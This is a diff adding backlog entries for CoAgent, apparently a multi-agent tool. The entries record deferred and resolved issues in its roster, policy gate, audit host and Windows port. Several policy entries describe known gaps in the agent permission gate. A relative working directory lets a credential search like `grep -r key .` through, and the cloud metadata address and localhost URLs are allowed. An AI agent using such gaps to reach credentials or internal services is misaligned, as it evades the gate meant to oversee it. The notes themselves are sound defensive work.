+- [ ] Windows kit (W-KIT): a hosted Windows build machine is the other option for when the Windows test suites exist
+  - Where: plan 15 section 5 Q2 option c; ci/proposed-workflow.yml:16
+  - Symptom: the kit only BUILDS programs on the Mac; it cannot run Windows tests
+  - Why deferred: a spend and a new place for secrets and code, the owner's call; not needed for the first link
+  - Discovered: 2026-11-20 during W-KIT
+- [ ] coagent-roster (ROSTER-SETTLE, design note §4.7): a kept entry could now carry its proposal record
+  - Where: crates/coagent-roster/src/deputy.rs `settle` and `next_keeping` (kept entries are built with `proposal: None`); design 06 §2.8.3 last paragraph
+  - Symptom: design 06 says a kept entry carries no proposal "because the proposal named an older version and rule 2 of 2.4 would refuse it". Since ROSTER-SETTLE an admission of epoch N names version N and is kept in version N+1, which is exactly what rule 2 of 2.4 asks, so the record COULD be carried and checked (REASONED; one known exception: two kept people whose proposals share an id, `DuplicateProposalId`). With keep-all the default, "no signed proposer" is now the normal fate of everyone a deputy lets in
+  - Why deferred: not in the ROSTER-SETTLE build (brief section 7); a decision for the coordinator (design note C-3)
+  - Discovered: 2026-11-20 during ROSTER-SETTLE
+- [ ] coagent-daemon (ROSTER-SETTLE, design note §4.11): what `SessionReport::grant_change` and `dropped` mean now
+  - Where: crates/coagent-roster/src/deputy.rs `SessionReport` (no signature change); the daemon's future use of `SessionChain`
+  - Symptom: `grant_change` is now `Some` on EVERY accepted version that carries a grant (the epoch is part of `GrantInfo` and changes every version). `dropped` holds both people the starter dropped and people the starter's computer never saw (design note O-1); only the first are on the dropped-keys list. A daemon that reads `grant_change` as "the starter changed the deputy" or `dropped` as "the starter dropped them" would be wrong
+  - Why deferred: daemon work (the daemon does not carry admissions yet; brief section 7)
+  - Discovered: 2026-11-20 during ROSTER-SETTLE
+- [ ] coagent-roster tests (ROSTER-SETTLE check N-4): `item13` builds, through `restamp`, a body that `settle` could not produce
+  - Where: crates/coagent-roster/tests/deputy_admission.rs `item13_a_key_both_member_and_admitted_is_reported_once_as_the_roster_member` (the `r4` version: `add(b, &v[4], …); restamp(b);`)
+  - Symptom: the version invites v4 directly while v4 is provisional, and neither keeps nor records it as dropped; `settle` with keep all refuses it (`DuplicateKey`) and with keep none records the drop. The test checks only the member side (a starter that skips the helper may send such a version, and members cannot check drops), so it hides no product behaviour; every other `restamp` call is made with nobody provisional, where `restamp` equals `settle` exactly
+  - Why deferred: ADDENDUM 2 note 7 (append only); a starter-side version of the case would go through `settle` and is a test design choice for the coordinator
+  - Discovered: 2026-11-20 by the independent check of ROSTER-SETTLE (head 528a721), N-4
+- [ ] Design note 14 §4.10: the example "25 dropped, 7 seats, drop all 7" cannot be constructed
+  - Where: design note 14 §4.10 (the coordinator's reference folder; `MAX_DROPPED_KEYS` = 32, `deputy.rs`)
+  - Symptom: the starter and the grant holder take two seats and an admission needs a third member (the proposer), so at most 5 seats can be set aside at limit 8. The tightest real case is 27 dropped + 5 seats (= 32), tested by the check (`tests/qa_settle_gate_rs/qa_settle_gate.rs` `qa_8e_…`: keeping the grant `DroppedKeysNoRoom`, drop all and withdraw accepted). The note's conclusion (drop all and withdraw always validates) stands
+  - Why deferred: the note is outside the repository (the coordinator's); ADDENDUM 2 note 7 (append only)
+  - Discovered: 2026-11-20 by the independent check of ROSTER-SETTLE (head 528a721), N-6
+- [ ] ROSTER-SETTLE: items the independent check listed as NOT TESTED (verdict at 528a721)
+  - Where: the gate ROSTER-SETTLE verdict, "NOT TESTED"
+  - Symptom: not tested by the check: (1) the daemon, audit and console sides of the ruling (carrying admissions, calling `settle`, the keep/drop screen; not in this build); (2) the design 06 amendment (note 14 §4.15; not in this build); (3) the builder's three committed-seed release property runs were not repeated by the check (it ran two seeds of its own and the committed seed once in a modified copy; the r2 final runs repeat all five on the merged head, recorded in the seat's STATUS); (4) the 104 red rows of 32beb56 were checked only as part of the full roster runner, not one by one
+  - Why deferred: (1) and (2) are later lanes; (3) is re-run by the builder, not by an independent party; (4) a row-by-row re-check is the next independent check's choice
+  - Discovered: 2026-11-20 by the independent check of ROSTER-SETTLE (head 528a721)
+- [ ] Windows listener: no test catches removal of the `yield_now` after a rejection (QA-WIN-IPC-R2 finding r2-m1)
+  - Where: crates/coagent-ipc/src/windows.rs `IpcListener::accept` (`tokio::task::yield_now().await;` on the reject path, WIN-IPC ADDENDUM 1 m-3)
+  - Symptom: the re-check's mutant R5 (that line removed) passes every test, run on macOS or written for Windows; no test floods the listener with a refused client. Test to add (Windows): on a current-thread runtime, a separate OS thread re-opens the pipe in a tight loop while the listener's expected identity is made up; the test task asserts that a 10 ms timer fires within 500 ms
+  - Why deferred: no Windows machine, so it cannot be run or shown red here; README first-run item 17 (a manual flood) covers it by hand meanwhile
+  - Discovered: 2026-11-21 by the re-check QA-WIN-IPC-R2 (r2-m1)
+- [ ] coagent-policy (POLICY-MODE, Q1 ruled (c)): this product's own `inbox_read` and `wait` stay untaught, so the both-agree mode refuses them — design review F-1 stays OPEN
+  - Where: crates/coagent-policy/src/known.rs `KNOWN_TOOLS`; src/action.rs `classify` (the `mcp__` arm); docs/POLICY.md §3a; the mode's step [7c] in src/engine.rs
+  - Symptom: `mcp__plugin_coagent_link__inbox_read` and `mcp__plugin_coagent_link__wait` (defined by crates/coagent-mcp) are strict (T3 red card every time today); with the mode on they are the refused class "a tool the gate has not been taught", so an agent in the mode cannot read its inbox or wait for a peer (asserted by t21/t22)
+  - Why deferred: the coordinator's addendum 1 to the POLICY-MODE brief withdrew R7 (the two entries) from that dark build: it changes what `decide` returns with the mode absent, and it is its own lane. Inputs found by the POLICY-MODE seat for that lane: (1) the protected check file `crates/coagent-policy/tests/qa_strict_m2/qa_strict.rs` pins the taught list at exactly 24 names (`:10-15`, asserted `:23`) and treats these names as untaught (`:177`, `:214`, `:293`), so 4 of its tests fail with any entry; (2) `KnownTool.kind` must equal what `classify` gives: `Kind::Other` needs a new named arm in `classify` (today the `mcp__` arm gives `Kind::Service`), while `Kind::Service` makes a grant's `service` line (`src/engine.rs:1000-1012`) able to auto-allow a call that carries peer text
+  - Discovered: 2026-11-20 during POLICY-MODE (STOP Q1, ruled (c) by addendum 1); the 2026-11-18 entry "this product's own MCP tools other than `share`/`send` have no known-tools entry" stays open; so does the preview's entry "`KNOWN_TOOLS` entries owed for this product's own `inbox_read` and `wait`" (2026-11-19, above)
+- [ ] coagent-policy (POLICY-MODE, check note N-1): the mode value can be built from any crate; "dark" holds by usage only
+  - Where: crates/coagent-policy/src/bypass.rs `BypassView` (four `pub` fields, derives `Clone`); src/engine.rs `decide_with_mode` (`pub`, re-exported at the crate root)
+  - Symptom: any crate can build a `BypassView` with a struct literal and call `decide_with_mode(.., Some(&view), ..)`; nothing (no feature flag, constructor guard or source-audit test) stops a lane from switching the mode on by accident. Today nothing outside the policy crate names either (dark grep).
+  - Why deferred: the brief fixed the fields as `pub` (R3) and kept this build inside the policy crate; a source-audit test (which crate may name `BypassView` / `decide_with_mode`) belongs to the lane that switches the mode on (design review §4.1 item 9), in the daemon
+  - Discovered: 2026-11-20 by the independent check of POLICY-MODE (N-1); recorded in the fix round (addendum 3)
+- [ ] coagent-policy (POLICY-MODE, check note N-5): the docs row of `BYPASS_REFUSED_WORDS` is checked by `t21`, not by `t12_docs`
+  - Where: docs/POLICY.md §4 (the generated `BYPASS_REFUSED_WORDS` row); crates/coagent-policy/tests/t21_bypass_refusals.rs `the_word_list_and_the_steps_are_documented`; tests/t12_docs.rs (checks only the three path tables and the tool list)
+  - Symptom: the guarantee is the same (the row is built from the constant and must be in the doc), but a reader looking for every generated doc row in `t12_docs` will not find this one there
+  - Why deferred: `t12_docs` was outside the POLICY-MODE build's owned paths; moving the check there is a small change for a later lane that owns that file
+  - Discovered: 2026-11-20 by the independent check of POLICY-MODE (N-5); recorded in the fix round (addendum 3)
+- [ ] coagent-policy (POLICY-MODE, re-check M-1b, a known limit by the owner's ruling): with the mode on and the sandbox verified, a shell command whose hook working directory is RELATIVE is allowed
+  - Where: crates/coagent-policy/src/action.rs `shell_execute` (the `Cwd` target is normalised against `/`, so `rel` becomes the resolved `/rel`); src/engine.rs `refused_class` (the unresolved-path class sees a `NormPath::Certain`); docs/POLICY.md §11; tests/t21_bypass_refusals.rs `known_limit_relative_shell_cwd_is_allowed_with_verified_sandbox` (pins today's behaviour)
+  - Symptom: `Bash` from hook `cwd` `rel`, `.` or `notes`, sandbox verified: a mode allow (the re-check: 33 decisions, e.g. `grep -r key .`, which from the absolute home folder is refused as a credential-folder search). With the mode absent it is today's card
+  - Why deferred: the owner's card `general-c2c-policy-mode-recheck-nogo-1120` = b ("Write it down as a known limit and merge"). Owner of the fix: the lane that switches the mode on. The fix: refuse in the mode a shell command whose hook working directory was not absolute, without changing the mode-absent card (today `OutsideWorkspace`); that fact does not reach step 7c now (both the `Cwd` target and `Action.cwd` are normalised against `/`). When fixed, the pinning test is replaced, not deleted
+  - Discovered: 2026-11-20 by the short re-check of POLICY-MODE (M-1b); recorded 2026-11-21 (addendum 5)
+- [ ] coagent-policy (POLICY-MODE, re-check notes n-B and n-C): two fetch shapes for the switch-on lane to weigh
+  - Where: crates/coagent-policy/src/action.rs `url_host`; src/engine.rs `refused_class` (class "a fetch that is not to a web address"); docs/POLICY.md §2 step 7c and §10 rule 34
+  - Symptom: (n-B) in the mode, a non-ASCII host typed as such (`https://bücher.example/`) and a raw space in a URL are refused (the punycode form `xn--…` works); both are listed in the docs. (n-C) a bare IP is an http URL with a host, so `http://169.254.169.254/latest` (the cloud metadata address), `http://127.0.0.1/` and `http://localhost:3000/` are mode-allowed: inside the rule as ruled (addendum 4 (b1)), not a defect
+  - Why deferred: both are as ruled; whether the mode should allow non-ASCII hosts, or refuse local, link-local and metadata addresses, is for the lane that switches the mode on (and the owner) to weigh
+  - Discovered: 2026-11-20 by the short re-check of POLICY-MODE (n-B, n-C); recorded 2026-11-21 (addendum 5)
+- [ ] AUDIT-HOST: the crate's non-Unix branch was not compiled for Windows (brief P-10)
+  - Where: crates/coagent-audit-host/src/fsio.rs (`#[cfg(not(unix))] impl SafeDir`: every open refuses with `DirError::Unsupported`)
+  - Symptom: `cargo check --target x86_64-pc-windows-msvc -p coagent-audit-host` stops in the build script of `ring` (a dependency of the workspace's crypto crates) for want of the Windows C toolchain, before this crate is compiled; the refusal branch is written, but no compiler has checked it (UNVERIFIED)
+  - Why deferred: Windows is outside the AUDIT-HOST lane (brief section 7, "beyond P-10's refusal"); the Windows kit lane (W-KIT) brings the toolchain that can check it
+  - Discovered: 2026-11-21 during AUDIT-HOST
+  - RESOLVED 2026-11-24 by lane AUDIT-HOST-FIX (FR-8 = a), as a TYPE-CHECK only: with the Windows kit's tools and cache (as `scripts/windows/build.sh:49-61` sets them) and a separate target folder, `cargo xwin check --locked --offline --target x86_64-pc-windows-msvc -p coagent-audit-host --lib`, and the same with `--all-targets`, exit 0 (ring's C build passes under clang-cl); a planted `compile_error!` inside the `cfg(not(unix))` impl and a planted type error in it each make both commands fail on their line. The check's dead-code warnings for the Unix-only items were given justified `cfg_attr(not(unix), allow(dead_code))`. The branch has never RUN on Windows; no Windows test exists
+- [ ] AUDIT-HOST: the seal window's queue is shared by every sender (for the daemon lane)
+  - Where: crates/coagent-audit-host/src/host.rs `AuditHost::apply` (window queue: 256 calls, 4 MiB)
+  - Symptom: the host cannot tell which member sent (or relayed) an inbound object, so one sender that fills the queue makes the others' calls `Busy` until the window closes (one seal; nothing dropped; they are offered again after)
+  - Why deferred: the authenticated sender is known only to the daemon's channel; a per-sender share, and message rate limits (D3), are the daemon's (docs/AUDIT-HOST.md §9, §11)
+  - Discovered: 2026-11-21 during AUDIT-HOST
+  - 2026-11-25 (AUDIT-WIRE): not reached: no window is open between engine steps
+- [ ] AUDIT-HOST: the timer trigger's last seal is kept in memory only
+  - Where: crates/coagent-audit-host/src/host.rs (`last_seal_ms`, set at open and at each seal)
+  - Symptom: after a restart the timer counts from the open, not from the last seal before it, so a host restarted more often than its interval never seals by timer (the owner's command and the own-space triggers are unaffected)
+  - Why deferred: the timer is off by default (DQ-S1, the owner's); keeping the time of the last seal needs a decision on what the timer measures (wall time since a seal, or running time)
+  - Discovered: 2026-11-21 during AUDIT-HOST
+  - 2026-11-25 (AUDIT-WIRE): timer not wired
+- [ ] AUDIT-HOST (check note N-2): the lock file is opened with `create(true)` before the folder's entries are checked
+  - Where: crates/coagent-audit-host/src/host.rs `layout` (the `lock` open before `check_entries`)
+  - Symptom: a `lock` that is a dangling symbolic link makes the open create the link's target file (outside the folder) before the entry check refuses `Symlink`; only the folder's owner can plant such a link (REASONED from `open(O_CREAT)`, the refusal itself tested by the check)
+  - Why deferred: addendum 1 puts the check's notes in BACKLOG only; the fix is `O_NOFOLLOW` on the lock's open (or the entries checked first)
+  - Discovered: 2026-11-21 by the independent check of AUDIT-HOST (head 35f7e89)
+  - RESOLVED 2026-11-24 by lane AUDIT-HOST-FIX (FR-3 = a): `open_lock` in host.rs opens with `create_new` first (which refuses any existing name, a dangling link included) and, when the name exists, refuses a symbolic link (`Symlink("lock")`) before opening without `create`; no new dependency, no `O_NOFOLLOW` constant. Test `tests/fix2_lock.rs::n2_a_dangling_lock_link_creates_nothing` (the target is never created), red row `lock_created_before_check`; `n2_create_new_does_not_follow_a_dangling_link` shows this filesystem's own `create_new` refuses a dangling link
+- [ ] AUDIT-HOST (check note N-3): after the store is poisoned during a seal's collection, `status()` and `export()` fail until the next change
+  - Where: crates/coagent-audit-host/src/host.rs `status`, `export` (they read the store; a poisoned store refuses `list`)
+  - Symptom: a directory-sync failure inside the collection is not an error of `seal_commit` (garbage is counted instead), so the seal answers Ok while the store is poisoned; the read-only calls then fail until the next change re-opens the store from disk
+  - Why deferred: addendum 1 puts the check's notes in BACKLOG only; a fix is a re-open after a seal whose store ended poisoned
+  - Discovered: 2026-11-21 by the independent check of AUDIT-HOST (head 35f7e89)
+  - RESOLVED 2026-11-24 by lane AUDIT-HOST-FIX (FR-4 = a): after `seal_commit` answers Ok, a poisoned store is opened again from disk; the seal still reports Ok, a failed re-open leaves the host closed. Test `src/tests/fix2.rs::n3_reads_work_after_a_poisoned_seal`, red row `seal_keeps_poisoned_store`
+- [ ] AUDIT-HOST (check note N-4): no test reads an anchor file that cannot be read
+  - Where: crates/coagent-audit-host/src/host.rs `read_anchor_file` (not found: none; unreadable or not an anchor: an error)
+  - Symptom: the check's mutation M13 (an unreadable anchor file treated as absent) survives every test; mostly fail-closed anyway (a missing current refuses), but unguarded
+  - Why deferred: addendum 1 puts the check's notes in BACKLOG only; the guard is a test with a damaged `anchors/current` and `anchors/pending`
+  - Discovered: 2026-11-21 by the independent check of AUDIT-HOST (head 35f7e89)
+  - RESOLVED 2026-11-24 by lane AUDIT-HOST-FIX (FR-5 = a, test only): `tests/fix2_anchor.rs::n4_an_unreadable_anchor_refuses_the_open` (bad magic, wrong digest, a directory; current and pending; the unanchored setting on), red row `unreadable_anchor_is_absent` (the check's M13)
+- [ ] AUDIT-HOST (check note N-5): leftover temporary files accumulate across stops and are never deleted
+  - Where: crates/coagent-audit-host/src/fsio.rs, dir.rs (P-5: never read, never deleted, counted; more than 64 in one directory refuse the open)
+  - Symptom: after 65 stops at the wrong moment in one directory the open refuses until the owner moves the leftovers away (stated, fail closed, by the ruling P-5)
+  - Why deferred: by design (P-5); a tool for the owner to quarantine leftovers, or a different ruling, is for the coordinator and the owner
+  - Discovered: 2026-11-21 by the independent check of AUDIT-HOST (head 35f7e89)
+- [ ] AUDIT-HOST (re-check P-r2-1, pre-existing, identical at 35f7e89): a record that LANDED is answered with an error when a second write fails inside the P-4 re-open
+  - Where: crates/coagent-audit-host/src/host.rs `mutate` → `reopen` (at the head checked, 680d333: `host.rs:1120`, and inside `reopen` the `?` of `reoffer_limits`/`write_limits` `:910` and of `settle_pending`/`save_current` `:919`, both before `landed` is computed)
+  - Symptom: a record whose store directory sync fails (P-4) and then one write of the re-open fails (`anchors/limits` or `anchors/current`) is answered `Err(Dir(Io {.. "anchors/limits" }))` or `Err(AnchorNotSaved)` although own seq went 3 → 4; a caller that retries on the error records the act twice (two failures in one call, e.g. a full disk); this breaks the "never records it twice" promise of docs/AUDIT-HOST.md §3 P-4 (qualified there with a pointer here)
+  - Fix sketch: compute `landed` even when the re-open's later steps fail (e.g. return `Reopened { landed, .. }` carrying the second error) and test it
+  - Why deferred: pre-existing (not from the fix round); the re-check's notes are docs and BACKLOG only (addendum 2); to fix BEFORE the daemon is wired (L8)
+  - Discovered: 2026-11-21 by QA-AUDIT-HOST-R2, probe `qa2_p4_then_a_second_write_fails_in_the_reopen`
+  - RESOLVED 2026-11-24 by lane AUDIT-HOST-FIX (FR-1 = a, FR-2 = a): the re-open's later writes no longer decide the answer (kept as host state, `limits_dirty` beside `anchor_dirty`, refusing the next change); a re-open with no member answers `HostError::LandedUnknown`; all three callers. The answer table is docs/AUDIT-HOST.md §3. Tests `src/tests/fix2.rs::g01_*` (three), red rows `reopen_hides_landed` (two tests) and `release_reopen_hides_landed`
+- [ ] AUDIT-HOST (re-check N-r2-2): `release`'s Ok branch can return early without clearing `pending_held` or saving current
+  - Where: crates/coagent-audit-host/src/host.rs `release`, the Ok branch's re-encode and second archive write with `?` (`host.rs:1188-1189` at 680d333)
+  - Symptom: if the real release's bundle differs from the dry run's and that re-encode or archive write fails, the call returns through `?` with `pending_held` still set and `current` not saved; later saves of `current` then leave the pending anchor in place until a seal step 4, a release or a re-open clears the flag
+  - Why deferred: unreachable unless the dry and real release bundles differ (the same export of the same store, signed by the same key); the re-check's notes are docs and BACKLOG only (addendum 2)
+  - Discovered: 2026-11-21 by QA-AUDIT-HOST-R2
+  - RESOLVED 2026-11-24 by lane AUDIT-HOST-FIX (FR-6 = a): the flag is cleared and current saved on every path, then a failed second archive write is answered. Test `src/tests/fix2.rs::nr22_release_clears_pending_on_every_path` (a `cfg(test)` hook), red row `release_early_return`
+- [ ] Windows data folder: owner and access list are not read or enforced
+  - Where: crates/coagent-daemon/src/datadir.rs `DataDir::open_windows` and the Windows bodies of `read`, `open_temp`, `quarantine_dir`
+  - Symptom: on Windows the only check is that the data folder is inside `USERPROFILE` (text rule, then a walk refusing reparse points); NOT checked: who owns the folder, its access list, whether Windows keeps other users out of the profile, folders above the profile; printed at start and in `status.data_dir_check`
+  - Why deferred: OWED before any Windows build goes to another person (the owner's ruling of 2026-11-20, card general-c2c-win-data-folder-1120). Needs unsafe Windows calls: decide whether they live in coagent-ipc, which already has token code, or in a new small crate (the daemon forbids unsafe)
+  - Discovered: 2026-11-22 during W-DAEMON
+- [ ] Windows: `USERPROFILE` is trusted as found
+  - Where: crates/coagent-daemon/src/datadir.rs `win_profile_from_env`; engine.rs `run` (the one reader)
+  - Symptom: whoever sets the daemon's environment sets the fence; no system call checks that the value is the real profile
+  - Why deferred: reading the profile from the system needs unsafe calls (part of the owed access check above)
+  - Discovered: 2026-11-22 during W-DAEMON
+- [ ] Windows: no folder sync and no atomicity claim for the state-file write
+  - Where: crates/coagent-daemon/src/datadir.rs Windows `write_atomic`, `quarantine`, `quarantine_bytes`
+  - Symptom: the file is synced, then renamed over the target; the folder is NOT synced; whether the rename is atomic, survives a power loss, or succeeds while a scanner holds the target open is UNVERIFIED (every failure is returned; the paths fail closed)
+  - Why deferred: a PC run can show the replacement works on one machine; atomicity and power-loss behaviour need a design decision and Microsoft's own pages read
+  - Discovered: 2026-11-22 during W-DAEMON
+- [ ] Windows: a closed console window, a logoff, Ctrl-Break or a task-manager kill ends the daemon without `shutdown`
+  - Where: crates/coagent-daemon/src/engine.rs `StopSignals` (Ctrl-C only on Windows)
+  - Symptom: that is the crash path the recovery rules cover (docs/DAEMON.md rows 45, 46); tokio's `ctrl_close` and `ctrl_break` (tokio-1.54.1 src/signal/windows.rs:259, :231) are not used
+  - Why deferred: how long Windows waits after a close before it ends the process is UNVERIFIED; not in the W-DAEMON build
+  - Discovered: 2026-11-22 during W-DAEMON
+- [ ] Windows: hosting a relay is not ported (the daemon refuses with a fixed text)
+  - Where: crates/coagent-daemon/src/relay_child.rs (`/bin/kill` to end and probe a process, a duplicate of descriptor 0, the children's empty environment and working directory `/`); main.rs `me.with_file_name("coagent")`, the helper's name (on Windows it would be `coagent.exe`)
+  - Symptom: `invite` with no outside relay and a restored host session answer "this build cannot host a relay on Windows: …" (engine.rs `WINDOWS_NO_HOST_TEXT`)
+  - relay_child.rs: three items carry cfg_attr(not(unix), allow(dead_code)) until hosting is ported to Windows; remove them then.
+  - Why deferred: out of the W-DAEMON build (W-7); whether a Windows program starts with an empty environment is UNVERIFIED
+  - Discovered: 2026-11-22 during W-DAEMON
+- [ ] Windows: gate mode is refused
+  - Where: crates/coagent-daemon/src/main.rs (`--gate`, `engine::WINDOWS_GATE_REFUSED_TEXT`); src/gate.rs judges every path by the Unix rules (`HostOs::Posix`, `PosixNormaliser`)
+  - Symptom: `coagentd --gate` exits 2 on Windows; nothing on that machine is checked by CoAgent
+  - Why deferred: the Windows gate depends on spike W1 and the policy crate's Windows path rules being run (04 §5.8; plan 15 section 4)
+  - Discovered: 2026-11-22 during W-DAEMON
+- [ ] Windows: the daemon's existing test files and the unit tests inside `src/` are not compiled for Windows
+  - Where: crates/coagent-daemon/tests/* (all but `win_*.rs`; `lsof`, `/bin/kill`, shells, Unix modes, `daemon.sock`), src/datadir.rs and src/store.rs unit tests (`std::os::unix`)
+  - Symptom: a Windows type-check or PC run must name targets one by one (`--lib --bins --test win_rules --test win_datadir --test win_guest`); `--all-targets`, `--tests` or a bare `cargo test -p coagent-daemon` fail for a reason that is not the code's
+  - Why deferred: several are protected check files that need rulings; a Windows test support layer is the W-TESTS lane
+  - Discovered: 2026-11-22 during W-DAEMON
+- [x] Stale sentences about Windows in files W-DAEMON may not edit
+  - Where: crates/coagent-daemon/src/lib.rs:6 ("a 0600 Unix socket"); src/relay_child.rs:25 ("Unix-only parts: …") and :550 ("UNTESTED (the crate is Unix-only today)")
+  - Symptom: true for Unix; on Windows the connection is a named pipe and the crate now compiles
+  - Why deferred: those files are outside the W-DAEMON lane's owned list
+  - Discovered: 2026-11-22 during W-DAEMON
+  - Resolved: DAEMON-NOTES at abc4536 (the three sentences rewritten; test `tests/dn_comments.rs`)
+- [ ] Windows: another program of the same user can open a further instance of the daemon's named pipe
+  - Where: crates/coagent-ipc/src/windows.rs (the pipe's access list: `O:<user-sid>D:P(A;;GA;;;<logon-sid>)`)
+  - Symptom: seen on the owner's PC run WO-1 item 3 of 2026-11-21: a second process of the SAME user and logon session called CreateNamedPipeW without the first-instance flag on a bound name and CREATED a further instance (GA includes the right to create a pipe instance), so it can stand beside the daemon's listener and receive some clients' connections; listed in docs/DAEMON.md 6a NOT CHECKED
+  - Why deferred: the connection crate's access list, for that crate's owner; the same trust line as on Unix (a same-user program can reach the socket) (REASONED)
+  - Discovered: 2026-11-22 during W-DAEMON
+- [x] preview/demo/windows.md is stale after W-DAEMON — RESOLVED 2026-11-22 by lane WIN-FOLLOWUP (W-10)
+  - Where: preview/demo/windows.md:3-5 ("`coagentd.exe` is NOT YET built") and :58-59 ("The data-folder rule on Windows is not decided"); also :35 advises `--coagent` if the daemon "cannot start the relay", while on Windows the daemon now refuses to host
+  - Symptom: the guest text no longer matches the daemon (the rule is docs/DAEMON.md 6a; hosting is refused)
+  - Why deferred: preview/** is not the W-DAEMON lane's
+  - Discovered: 2026-11-22 during W-DAEMON
+  - Closed: 2026-11-22 by lane WIN-FOLLOWUP (W-10): the guest text rewritten to what is true, each Windows line tagged RAN ON PC at a commit (with its work order) or NEVER RUN: `coagentd.exe` exists (built on the PC; by the kit, never started on Windows); the guest needs `coagentd.exe` only; the `--coagent` advice removed (hosting is refused on Windows); the data-folder rule pointed to docs/DAEMON.md 6a; Ctrl-C as run 3 showed; the Command Prompt quoting form as WO-7 part 1 ran it; `ctl` exit codes; `reply` needs `re`. Docs only; nothing to run on the PC.
+- [x] coagent-relay: `abuse::oversize_at_the_real_design_cap` fails on Windows — RESOLVED 2026-11-22 by lane WIN-FOLLOWUP (W-5)
+  - Where: crates/coagent-relay/tests/abuse.rs:62 (`.unwrap()` on `a.send_binary(vec![1u8; MAX_FRAME_BYTES + 1])`)
+  - Symptom: on the owner's PC run WO-2 of 2026-11-21: `ClientError("IO error: An existing connection was forcibly closed by the remote host. (os error 10054)")`; reading of the PC seat (UNVERIFIED): the relay cuts the oversize frame as designed while the client is still writing, and Windows returns WSAECONNRESET (10054) to the write; whether the relay's cut counter reached 1 was not checked; cargo stopped there, so later relay test files did not run on the PC
+  - Why deferred: not the W-DAEMON lane's crate
+  - Discovered: 2026-11-22 during W-DAEMON
+  - Closed: 2026-11-22 by lane WIN-FOLLOWUP (W-5): the test accepts the send's `Ok` or `Err` on every system (the relay may cut while the client writes); the property is still the relay's `Oversize` cut counter; the name is unchanged (relay runner M10 still RED on the Mac). RAN ON PC at `97ccf0d` (Friday's WO-8, 2026-11-22): it passed; the relay crate 125 passed, 0 failed, 5 ignored.
+- [x] coagent-cli: the test targets do not build on Windows — RESOLVED 2026-11-22 by lane WIN-FOLLOWUP (W-7)
+  - Where: crates/coagent-cli/tests/cli.rs, identity_cli.rs, identity_file.rs, support/mod.rs (`std::os::unix`, Unix metadata and mode calls)
+  - Symptom: on the owner's PC run WO-2 of 2026-11-21: first error E0433 "cannot find `unix` in `os`" at crates/coagent-cli/tests/support/mod.rs:7:14; the CLI's library and programs build
+  - Why deferred: not the W-DAEMON lane's crate (a Windows test layer or `cfg` lines, with rulings)
+  - Discovered: 2026-11-22 during W-DAEMON
+  - Closed: 2026-11-22 by lane WIN-FOLLOWUP (W-7): test targets build; the identity tests are Unix-only by `cfg` (`#![cfg(unix)]` on identity_cli.rs and identity_file.rs, so support/mod.rs is Unix-only too), and in cli.rs the three tests that use `kill` or a non-UTF-8 byte argument, with the helpers and imports only they use; `cargo xwin check`/`clippy -D warnings` of `-p coagent-cli --tests` exit 0 on the Mac (kit method). A Windows layer for the identity tests is NOT done (another lane). RAN ON PC at `97ccf0d` (Friday's WO-8, 2026-11-22): every cli test target built; 11 passed (lib 6, tests/cli.rs 5, the identity programs 0 tests each), 0 failed.
+- [x] Source-text tests fail on a Windows checkout with CRLF line ends — RESOLVED 2026-11-22 by lane WIN-FOLLOWUP (W-4)
+  - Where: any test that `include_str!`s a source file and matches a pattern holding `\n` (seen: coagent-crypto `it_gate_return::f9_seal_record_is_not_public_api`, tests/gate_return.rs:109)
+  - Symptom: on the owner's PC run WO-2 of 2026-11-21 git had core.autocrlf=true, so the working copy had CRLF; the pattern did not match and `assert_ne!` failed (not a behaviour failure)
+  - Why deferred: a root `.gitattributes` forcing `eol=lf` is its own small lane (it changes every file's checkout on Windows); meanwhile a PC work order can clone with `git -c core.autocrlf=false` (W-DAEMON Q-B)
+  - Discovered: 2026-11-22 during W-DAEMON
+  - Closed: 2026-11-22 by lane WIN-FOLLOWUP (W-4): a root `.gitattributes` holding `* text=auto eol=lf` (its own commit); `git add --renormalize .` changed no other file (0 blobs hold a CR). A working tree checked out before it with `core.autocrlf=true` keeps its CRLF files until checked out again (docs/WINDOWS-TESTS.md). RAN ON PC at `97ccf0d` (Friday's WO-8, 2026-11-22): a clone with the default settings (system `core.autocrlf=true`) checked out LF (`i/lf w/lf attr/text=auto eol=lf`), `git status --porcelain` empty, coagent-crypto 75 of 75 (`f9_seal_record_is_not_public_api` included). Not for an EXISTING tree: see the entry "An old Windows checkout silently keeps CRLF" (RAN ON PC at `a074aca`, WO-10).
+- [ ] Windows: one Ctrl-C test ended the daemon with no stop line (observed once, cause not known)
+  - Where: crates/coagent-daemon/src/engine.rs `run` and `StopSignals`; tests/win_guest.rs `ctrl_c_stops_cleanly`
+  - Symptom: PC run 2 (Friday's WO-5, commit 07a9d13, 2026-11-22), attempt 1, first start in a fresh data folder: the owner pressed Ctrl-C once and the prompt came back; the log held the notice, "created a new device identity …", "started: …, IPC socket ready" and a `^C` line, but no "Ctrl-C received; stopping" and no "stopped"; it was last written ~80 s after the start, and a second command could not open it ("being used by another process") although no coagentd was found later. Attempt 2, same binary, same folder (identity reused), under a process watcher: clean ("Ctrl-C received; stopping", "stopped"). The code at 07a9d13 armed tokio's console handler only at the loop's first poll, after the "started" line; Ctrl-Break, a close event, or a Ctrl-C before the arming each end the process by Windows' default with no stop line (tokio-1.54.1 src/signal/windows/sys.rs `handler`: an event with no listener returns 0). Which one happened is not known.
+  - Why deferred: the arming was moved before the "started" line (W-DAEMON, after run 2). PC run 3 (Friday's WO-6, commit 5b008c8) ran the Ctrl-C test twice under a process watcher, a fresh folder (new identity) and the same folder again: both stopped cleanly, exit code 0, no `^C` line. Not reproduced in those two tries; the cause of attempt 1 is still NOT known (the fix may or may not have been it; a Ctrl-Break or a close event would still end it this way). Stays open as observed once.
+  - Discovered: 2026-11-22 during W-DAEMON (PC run 2)
+- [x] Windows: the reserved-name list misses COM0, LPT0, COM¹-³, LPT¹-³, CONIN$, CONOUT$, CLOCK$ (check N-1) — RESOLVED 2026-11-22 by lane WIN-FOLLOWUP (W-1)
+  - Where: crates/coagent-daemon/src/datadir.rs `WIN_RESERVED` (the brief's 22 names)
+  - Symptom: the pure rule accepts a data folder named, e.g., `C:\Users\ann\COM¹` or `C:\Users\ann\CONIN$` (2,370 + 2,322 of the check's 400,000 generated pairs hold one); Microsoft's naming page lists the first eight as reserved (from memory, UNVERIFIED; CONIN$, CONOUT$, CLOCK$ also UNVERIFIED). Not an escape from the profile (as a middle name an ordinary folder; as the last name the walk requires a directory, REASONED, NEVER RUN). PC item P-1 of the check's section 12 would show what Windows does
